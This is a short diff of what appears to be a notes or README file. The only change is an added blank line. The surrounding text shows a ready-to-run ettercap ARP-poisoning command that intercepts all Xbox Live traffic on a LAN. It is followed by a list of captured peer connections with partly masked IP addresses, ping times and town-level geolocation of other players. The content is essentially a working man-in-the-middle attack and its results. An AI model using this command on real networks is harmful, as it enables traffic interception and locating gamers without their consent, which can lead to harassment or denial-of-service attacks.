@@ -29,6 +29,7 @@ Using ettercap ARP poisoning to intercept all xbox live traffic.
 ettercap -Tq -i eth0 -M arp:remote /192.168.1.100/ /192.168.1.254/ -P autoadd 2>/dev/null
 
 Active connection list:
+
 192.168.1.100:3074  -    82.23.12.XXX:3074  U active  TX: 1420176 RX: 0 PING DST min/avg/max: 37.4/39.6/41.7 ms loss: 0%, United Kingdom, England, Dunstable
 
 192.168.1.100:3074  -   88.108.47.XXX:3074  U active  TX: 3768 RX: 0 PING DST No Reply, United Kingdom
